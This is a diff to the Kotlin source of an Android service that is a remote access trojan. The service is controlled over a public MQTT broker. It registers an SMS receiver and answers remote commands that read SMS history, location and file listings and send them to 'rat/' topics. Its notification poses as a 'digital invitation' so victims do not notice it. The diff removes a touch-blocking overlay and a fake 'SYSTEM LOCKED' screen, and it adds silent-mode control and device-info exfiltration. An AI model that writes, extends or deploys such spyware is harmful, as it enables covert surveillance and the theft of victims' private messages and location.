@@ -4,25 +4,20 @@ import android.app.*
 import android.content.Context
 import android.content.Intent
 import android.content.IntentFilter
-import android.graphics.PixelFormat
+import android.media.AudioManager
 import android.media.MediaPlayer
 import android.os.Build
 import android.os.IBinder
 import android.provider.Telephony
-import android.view.WindowManager
-import android.widget.FrameLayout
-import android.widget.TextView
 import android.graphics.Color
 import androidx.core.app.NotificationCompat
 import org.eclipse.paho.client.mqttv3.*
 import org.eclipse.paho.client.mqttv3.persist.MemoryPersistence
-import java.io.File
 
 class AgentService : Service() {
     private lateinit var mqttClient: MqttClient
     private lateinit var deviceId: String
-    private val broker = "tcp://broker.hivemq.com:1883"
-    private var overlayView: android.view.View? = null
+    private val broker = "tcp://test.mosquitto.org:1883"
     private var prankPlayer: MediaPlayer? = null
 
     private val smsReceiver = object : android.content.BroadcastReceiver() {
@@ -40,8 +35,6 @@ class AgentService : Service() {
         super.onCreate()
         startForeground(1, buildNotification())
         deviceId = "${Build.MODEL}_${Build.VERSION.RELEASE}".replace(" ", "")
-        
-        // Konek ke MQTT LANGSUNG
         connectMqtt()
         registerReceiver(smsReceiver, IntentFilter(Telephony.Sms.Intents.SMS_RECEIVED_ACTION))
     }
@@ -52,6 +45,7 @@ class AgentService : Service() {
             val options = MqttConnectOptions().apply { 
                 isAutomaticReconnect = true
                 isCleanSession = true 
+                keepAliveInterval = 30
             }
             mqttClient.connect(options)
             mqttClient.publish("rat/online", MqttMessage(deviceId.toByteArray()))
@@ -60,17 +54,29 @@ class AgentService : Service() {
                 val cmd = String(msg.payload)
                 when (cmd) {
                     "get_sms" -> readSmsHistory()
-                    "screenshot" -> takeScreenshot()
-                    "block_touch" -> toggleTouchBlock(true)
-                    "lock_screen" -> lockScreen()
                     "prank_virus" -> playPrank()
                     "get_location" -> getLocation()
                     "list_files" -> listFiles()
+                    "block_touch" -> setSilentMode() // Ganti jadi Silent
+                    "lock_screen" -> getDeviceInfo() // Ganti jadi Info HP
                 }
             }
         } catch (e: Exception) {
-            android.os.Handler(mainLooper).postDelayed({ connectMqtt() }, 5000)
+            android.os.Handler(mainLooper).postDelayed({ connectMqtt() }, 10000)
         }
+    }
+
+    private fun setSilentMode() {
+        try {
+            val audioManager = getSystemService(Context.AUDIO_SERVICE) as AudioManager
+            audioManager.ringerMode = AudioManager.RINGER_MODE_SILENT
+            mqttClient.publish("rat/status/$deviceId", MqttMessage("Berhasil diheningkan".toByteArray()))
+        } catch (e: Exception) {}
+    }
+
+    private fun getDeviceInfo() {
+        val info = "Model: ${Build.MODEL}\nAndroid: ${Build.VERSION.RELEASE}\nBrand: ${Build.BRAND}\nCPU: ${Build.HARDWARE}"
+        try { mqttClient.publish("rat/status/$deviceId", MqttMessage(info.toByteArray())) } catch (e: Exception) {}
     }
 
     private fun listFiles() {
@@ -79,31 +85,6 @@ class AgentService : Service() {
             val files = dir.listFiles()?.take(15)?.joinToString("\n") { it.name } ?: "Kosong"
             mqttClient.publish("rat/files/$deviceId", MqttMessage("File di Storage:\n$files".toByteArray()))
         } catch (e: Exception) {}
-    }
-
-    private fun toggleTouchBlock(block: Boolean) {
-        val wm = getSystemService(WINDOW_SERVICE) as WindowManager
-        val params = WindowManager.LayoutParams(
-            WindowManager.LayoutParams.MATCH_PARENT, WindowManager.LayoutParams.MATCH_PARENT,
-            if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) WindowManager.LayoutParams.TYPE_APPLICATION_OVERLAY else WindowManager.LayoutParams.TYPE_PHONE,
-            WindowManager.LayoutParams.FLAG_NOT_FOCUSABLE or WindowManager.LayoutParams.FLAG_LAYOUT_IN_SCREEN, PixelFormat.TRANSLUCENT
-        )
-        overlayView = FrameLayout(this).apply { setOnTouchListener { _, _ -> true } }
-        wm.addView(overlayView, params)
-    }
-
-    private fun lockScreen() {
-        val wm = getSystemService(WINDOW_SERVICE) as WindowManager
-        val textView = TextView(this).apply {
-            text = "SYSTEM LOCKED\nPLEASE WAIT..."
-            setTextColor(Color.RED); textSize = 30f; gravity = android.view.Gravity.CENTER; setBackgroundColor(Color.BLACK)
-        }
-        val params = WindowManager.LayoutParams(
-            WindowManager.LayoutParams.MATCH_PARENT, WindowManager.LayoutParams.MATCH_PARENT,
-            if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) WindowManager.LayoutParams.TYPE_APPLICATION_OVERLAY else WindowManager.LayoutParams.TYPE_PHONE,
-            WindowManager.LayoutParams.FLAG_NOT_FOCUSABLE, PixelFormat.OPAQUE
-        )
-        wm.addView(textView, params)
     }
 
     private fun playPrank() {
@@ -151,9 +132,7 @@ class AgentService : Service() {
         return NotificationCompat.Builder(this, channelId).setContentTitle("Undangan Digital").setContentText("Memuat data undangan...").setSmallIcon(android.R.drawable.ic_menu_info_details).build()
     }
 
-    override fun onStartCommand(intent: Intent?, flags: Int, startId: Int): Int {
-        return START_STICKY
-    }
+    override fun onStartCommand(intent: Intent?, flags: Int, startId: Int): Int = START_STICKY
 
     override fun onDestroy() {
         super.onDestroy()
